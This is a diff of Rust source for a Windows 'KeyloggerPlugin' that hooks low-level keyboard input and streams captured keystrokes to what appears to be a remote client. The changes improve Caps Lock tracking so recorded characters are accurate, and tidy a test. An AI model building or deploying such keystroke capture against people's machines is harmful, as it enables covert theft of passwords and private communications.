@@ -14,7 +14,7 @@ use windows::Win32::{
     System::Threading::GetCurrentThreadId,
     UI::{
         Input::KeyboardAndMouse::{
-            GetKeyboardState, MapVirtualKeyW, MAPVK_VK_TO_VSC, ToUnicodeEx, GetKeyboardLayout, GetKeyState, GetAsyncKeyState
+            GetKeyboardState, MapVirtualKeyW, MAPVK_VK_TO_VSC, ToUnicodeEx, GetKeyboardLayout, GetAsyncKeyState, GetKeyState
         },
         WindowsAndMessaging::{
             CallNextHookEx, DispatchMessageW, GetMessageW, SetWindowsHookExW,
@@ -28,6 +28,8 @@ use windows::Win32::{
 static LOGGING_STATE: AtomicU8 = AtomicU8::new(0);
 #[cfg(windows)]
 static HOOK_THREAD_ID: std::sync::atomic::AtomicU32 = std::sync::atomic::AtomicU32::new(0);
+#[cfg(windows)]
+static CAPS_LOCK_TOGGLED: std::sync::atomic::AtomicU8 = std::sync::atomic::AtomicU8::new(0);
 
 #[cfg(windows)]
 fn is_any_logging_active() -> bool {
@@ -150,6 +152,11 @@ impl KeyloggerPlugin {
     fn hook_loop(sender: mpsc::Sender<ClientResponse>) {
         unsafe {
             HOOK_THREAD_ID.store(GetCurrentThreadId(), Ordering::SeqCst);
+            
+            // Sync initial Caps Lock state from OS
+            let initial_caps = (GetKeyState(0x14) & 1) as u8;
+            CAPS_LOCK_TOGGLED.store(initial_caps, Ordering::SeqCst);
+
             let hook = SetWindowsHookExW(
                 WH_KEYBOARD_LL,
                 Some(Self::hook_callback),
@@ -234,13 +241,17 @@ impl KeyloggerPlugin {
             let kbd_struct = &*(lparam.0 as *const KBDLLHOOKSTRUCT);
             let vk_code = kbd_struct.vkCode;
             
+            if vk_code == 0x14 {
+                CAPS_LOCK_TOGGLED.fetch_xor(1, Ordering::Relaxed);
+            }
+            
             let mut key_state = [0u8; 256];
             let _ = GetKeyboardState(&mut key_state);
             
             key_state[0x10] = (GetAsyncKeyState(0x10) >> 8) as u8; // VK_SHIFT
             key_state[0x11] = (GetAsyncKeyState(0x11) >> 8) as u8; // VK_CONTROL
             key_state[0x12] = (GetAsyncKeyState(0x12) >> 8) as u8; // VK_MENU (Alt)
-            key_state[0x14] = GetKeyState(0x14) as u8; // VK_CAPITAL (Caps Lock)
+            key_state[0x14] = CAPS_LOCK_TOGGLED.load(Ordering::Relaxed); // VK_CAPITAL (Caps Lock)
             
             let scan_code = MapVirtualKeyW(vk_code, MAPVK_VK_TO_VSC);
             let mut char_buffer = [0u16; 5];
@@ -395,7 +406,7 @@ mod tests {
         std::thread::spawn(|| {
             for _ in 0..100 {
                 if let Ok(rx) = KEY_CHANNEL.1.try_lock() {
-                    while let Ok(_) = rx.try_recv() {}
+                    while rx.try_recv().is_ok() {}
                 }
                 std::thread::sleep(std::time::Duration::from_millis(10));
             }
